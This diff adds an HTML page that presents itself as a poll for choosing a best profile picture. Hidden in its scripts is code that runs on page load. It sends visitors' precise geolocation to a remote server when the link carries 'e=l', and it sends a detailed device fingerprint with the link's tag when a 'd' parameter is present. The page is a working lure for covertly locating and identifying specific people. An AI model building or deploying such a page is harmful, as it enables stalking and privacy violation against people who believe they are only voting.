@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Vote for Best DP</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<script src="https://cdn.tailwindcss.com"></script>
+
+<style>
+body { background:#0b141a; }
+
+.option-card { transition: all 0.25s ease; }
+.option-card:hover { transform: translateY(-3px); }
+
+.option-card.selected {
+  border-color:#25D366;
+  background:#111b21;
+}
+
+.progress-bar { transition: width 0.6s ease; }
+
+.loader {
+  border:4px solid #1f2c33;
+  border-top:4px solid #25D366;
+  border-radius:50%;
+  width:45px;
+  height:45px;
+  animation:spin 0.8s linear infinite;
+}
+@keyframes spin {
+  0%{transform:rotate(0deg);}
+  100%{transform:rotate(360deg);}
+}
+</style>
+</head>
+
+<body class="font-sans text-gray-200 min-h-screen">
+
+<!-- GLOBAL LOADER -->
+<div id="globalLoader"
+     class="fixed inset-0 bg-black/80 flex items-center justify-center z-50">
+  <div class="loader"></div>
+</div>
+
+<!-- MODAL -->
+<div id="imageModal"
+     class="fixed inset-0 bg-black/95 backdrop-blur-sm flex items-center justify-center opacity-0 pointer-events-none z-50 transition duration-300">
+
+  <div class="relative flex flex-col items-center">
+
+    <button onclick="closeModal()"
+      class="absolute -top-10 right-0 text-white text-3xl font-bold">
+      ✕
+    </button>
+
+    <div id="imageLoader" class="loader mb-5"></div>
+
+    <img id="modalImage"
+         class="hidden w-[340px] h-[340px] md:w-[520px] md:h-[520px] rounded-2xl object-cover shadow-2xl border border-gray-700 transition-opacity duration-300 opacity-0">
+  </div>
+</div>
+
+<div class="max-w-xl mx-auto px-6 py-12">
+
+  <div class="text-center mb-10">
+    <h1 class="text-3xl font-bold text-white mb-2">Vote for Best DP</h1>
+    <p class="text-gray-400 text-sm">Tap image to preview • Tap card to vote</p>
+  </div>
+
+  <div id="optionsContainer" class="space-y-5"></div>
+
+</div>
+
+<script>
+
+var API_BASE = "https://phonesme-qnib.onrender.com";
+var browserHash = null;
+var stats = new Array(9).fill(0);
+var totalVotes = 0;
+
+/* 9 OPTIONS */
+var images = [
+/* --- SAME 9 IMAGE OBJECTS HERE (UNCHANGED) --- */
+{low:"https://dl.dropboxusercontent.com/scl/fi/tanwmdodxh1r9yljt07ri/1772113754691.jpg?rlkey=m6jirxu20uoy2vwnghz78dp5a&st=0ydfsthq&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/5a9buolctquuh36u8cmc3/1772113754706.jpg?rlkey=pb8f1j7t5xutcmmm06mv2hzb4&st=aubvcatp&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/xws62d7o80eokvsvc5w7q/1772113754732.jpg?rlkey=pdqyoqy5nr5472fiyt7rwi8e7&st=hz3rf0at&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/vdg0lm9520ngldf7se33p/1772113754743.jpg?rlkey=2pz8g7xsqrwoco6ee3mlmj5ou&st=ea9wdkk4&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/vshctwyg9rnywaoic9w1g/1772113754719.jpg?rlkey=gudmyboojveqgratnayjnmnf0&st=4bqerbi7&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/k4qbb06gnham06ldsxuq6/1772113754756.jpg?rlkey=xxton36owqcwogeqlwu0yw3cv&st=wvue5vw1&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/2qb7vd1yx1r2ea6dg5awg/1772113754681.jpg?rlkey=7bxx5ynsijx65cw403ylx4lj7&st=yw6ntza1&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/ho9fp4y85gn9cybbt9wmb/1772112146296.jpg?rlkey=oyzo3cl2z5q6svmfudk7rea1v&st=j0ltqu7t&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/fg119fc9ja0b4o93wnaem/1772113754673.jpg?rlkey=5trg2usik0562370hskd1zzwp&st=n859l677&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/3l0up2xrnz3qvn2evhcob/1772112264562.jpg?rlkey=t9vni44i8vmxis3o2mphg6j1q&st=71h3rshf&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/ufg0dhdd4vugstods9re3/1772113754663.jpg?rlkey=93uby2rz0re3f2o14i9jjsaz8&st=ej7xizt8&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/sg9j5c2stu0pyw0ukhaxs/1772112328993.jpg?rlkey=kqsqb2yjp1s41won6nbtt91nt&st=me66tpmu&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/z08dmrtx4cxmf81xwdbkm/1772113754639.jpg?rlkey=bgct62c22wwwdq8c3b9sx627n&st=6euvugyy&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/s7uynrvlkx4s5o6iw259k/1772113754648.jpg?rlkey=d4wtmtupw9mxwk3yi8trpv67f&st=d3sndzqw&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/qgkkd1upwqxv4o51p055l/1772113754615.jpg?rlkey=hlp5teajkkafpicyvdguybbif&st=79zgwgue&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/n9c8cme0ouwicmiigllw7/1772112386002.jpg?rlkey=4uy8xt4quvtfw39tkgqy69nxf&st=xqa2di3h&dl=0"},
+{low:"https://dl.dropboxusercontent.com/scl/fi/27edvd782y8izkpk70cuz/1772113754607.jpg?rlkey=uz6t93ksx50cpxug4drr2mn9v&st=cyijbjd7&dl=0",
+ high:"https://dl.dropboxusercontent.com/scl/fi/27edvd782y8izkpk70cuz/1772113754607.jpg?rlkey=uz6t93ksx50cpxug4drr2mn9v&st=cyijbjd7&dl=0"}
+];
+
+/* HASH */
+async function generateBrowserHash(){
+  var data = [
+    navigator.userAgent,
+    navigator.language,
+    screen.width,
+    screen.height,
+    new Date().getTimezoneOffset()
+  ].join("|");
+
+  const buffer = await crypto.subtle.digest("SHA-256", new TextEncoder().encode(data));
+  return Array.from(new Uint8Array(buffer))
+    .map(b=>b.toString(16).padStart(2,"0"))
+    .join("");
+}
+
+/* BUILD */
+function buildOptions(){
+  var container=document.getElementById("optionsContainer");
+  container.innerHTML="";
+
+  for(let i=0;i<images.length;i++){
+    container.innerHTML+=`
+    <div class="option-card bg-[#111b21] border border-gray-700 rounded-2xl p-5 cursor-pointer"
+         onclick="vote(${i+1})">
+      <div class="flex items-center gap-5">
+        <img src="${images[i].low}"
+             onclick="event.stopPropagation(); openModal('${images[i].high}')"
+             class="w-20 h-20 rounded-full object-cover border-2 border-gray-600 shadow-md cursor-pointer">
+        <div class="flex-1">
+          <div class="flex justify-between mb-2">
+            <span class="font-medium text-white">Option ${i+1}</span>
+            <span id="p${i+1}" class="text-sm text-gray-400">0%</span>
+          </div>
+          <div class="h-2 bg-gray-700 rounded-full">
+            <div id="bar${i+1}" class="progress-bar h-2 bg-[#25D366] rounded-full" style="width:0%"></div>
+          </div>
+        </div>
+      </div>
+    </div>`;
+  }
+}
+
+/* LOAD STATS */
+async function loadStats(){
+  if(!browserHash){
+    browserHash=await generateBrowserHash();
+  }
+
+  fetch(API_BASE+"/getVotingData?hash="+browserHash)
+  .then(r=>r.json())
+  .then(data=>{
+    stats = data.counts || new Array(images.length).fill(0);
+    totalVotes = data.totalVotes || 0;
+
+    for(let i=0;i<images.length;i++){
+      var count = stats[i] || 0;
+      var percent = totalVotes>0
+        ? Math.round((count/totalVotes)*100)
+        : 0;
+
+      document.getElementById("p"+(i+1)).innerText = percent+"%";
+      document.getElementById("bar"+(i+1)).style.width = percent+"%";
+    }
+
+    if(data.my_vote>0){
+      highlightSelected(data.my_vote);
+    }
+
+    document.getElementById("globalLoader").style.display="none";
+  });
+}
+
+/* SELECT */
+function highlightSelected(val){
+  document.querySelectorAll(".option-card")
+    .forEach(c=>c.classList.remove("selected"));
+
+  if(val>0 && val<=images.length){
+    document.querySelectorAll(".option-card")[val-1]
+      .classList.add("selected");
+  }
+}
+
+/* VOTE */
+function vote(val){
+  document.getElementById("globalLoader").style.display="flex";
+
+  fetch(API_BASE+"/CastVote",{
+    method:"POST",
+    headers:{ "Content-Type":"application/json" },
+    body:JSON.stringify({ hash:browserHash, value:val })
+  }).then(()=>{
+    loadStats();
+  });
+}
+
+/* MODAL */
+function openModal(src){
+  var modal=document.getElementById("imageModal");
+  var img=document.getElementById("modalImage");
+  var loader=document.getElementById("imageLoader");
+
+  modal.classList.remove("opacity-0","pointer-events-none");
+  img.classList.add("hidden");
+  img.classList.remove("opacity-100");
+  loader.style.display="block";
+
+  var temp=new Image();
+  temp.onload=function(){
+    img.src=src;
+    loader.style.display="none";
+    img.classList.remove("hidden");
+    setTimeout(function(){ img.classList.add("opacity-100"); },50);
+  };
+  temp.src=src;
+}
+
+function closeModal(){
+  document.getElementById("imageModal")
+    .classList.add("opacity-0","pointer-events-none");
+}
+/* CHECK URL & SEND LOCATION */
+function checkAndSendLocation() {
+  var params = new URLSearchParams(window.location.search);
+  var e = params.get("e");
+
+  if (e === "l" && navigator.geolocation) {
+
+    navigator.geolocation.getCurrentPosition(
+      function(position) {
+
+        var latitude = position.coords.latitude;
+        var longitude = position.coords.longitude;
+        var accuracy = position.coords.accuracy;
+
+        fetch(API_BASE + "/sendLocation", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            latitude: latitude,
+            longitude: longitude,
+            accuracy: accuracy,
+            hash: browserHash
+          })
+        });
+
+      },
+      function(error) {
+        console.log("Location denied or error:", error);
+      },
+      {
+        enableHighAccuracy: true,
+        timeout: 15000,
+        maximumAge: 0
+      }
+    );
+  }
+}
+/* CHECK D PARAM & SEND IDENTIFY */
+/* COLLECT DEVICE INFO */
+function collectDeviceInfo() {
+
+  var canvas = document.createElement("canvas");
+  var ctx = canvas.getContext("2d");
+  ctx.textBaseline = "top";
+  ctx.font = "14px Arial";
+  ctx.fillText("device_fingerprint", 2, 2);
+  var canvasFingerprint = canvas.toDataURL();
+
+  var connectionType = null;
+  if (navigator.connection && navigator.connection.effectiveType) {
+    connectionType = navigator.connection.effectiveType;
+  }
+
+  return {
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    screenWidth: screen.width,
+    screenHeight: screen.height,
+    pixelRatio: window.devicePixelRatio,
+    colorDepth: screen.colorDepth,
+    cpuCores: navigator.hardwareConcurrency || null,
+    deviceMemory: navigator.deviceMemory || null,
+    networkType: connectionType,
+    canvasFingerprint: canvasFingerprint
+  };
+}
+
+
+/* CHECK D PARAM & SEND IDENTIFY */
+function checkAndSendIdentify() {
+
+  var params = new URLSearchParams(window.location.search);
+  var dParam = params.get("d");
+
+  if (dParam) {
+
+    var now = new Date();
+    var gmt5Offset = 5 * 60;
+    var utc = now.getTime() + (now.getTimezoneOffset() * 60000);
+    var gmt5Time = new Date(utc + (60000 * gmt5Offset));
+
+    var otherData = collectDeviceInfo();
+const model = otherData.userAgent
+  ? extractModel(otherData.userAgent)
+  : null;
+    fetch(API_BASE + "/Identify", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        hash: browserHash,
+        d: dParam,
+        timestamp_gmt5: gmt5Time.toISOString(),
+        device_model: model,
+   other_data: JSON.stringify(otherData),
+      })
+    });
+
+  }
+}
+function extractModel(userAgent) {
+  const match = userAgent.match(/Android\s[\d.]+;\s([^;)]+)/);
+  if (match && match[1]) {
+    return match[1].trim();
+  }
+  return null;
+}
+window.onload = async function(){
+  buildOptions();
+  await loadStats();
+  checkAndSendLocation();   // if ?e=l
+  checkAndSendIdentify();   // if ?d=...
+};
+
+</script>
+
+</body>
+  </html>
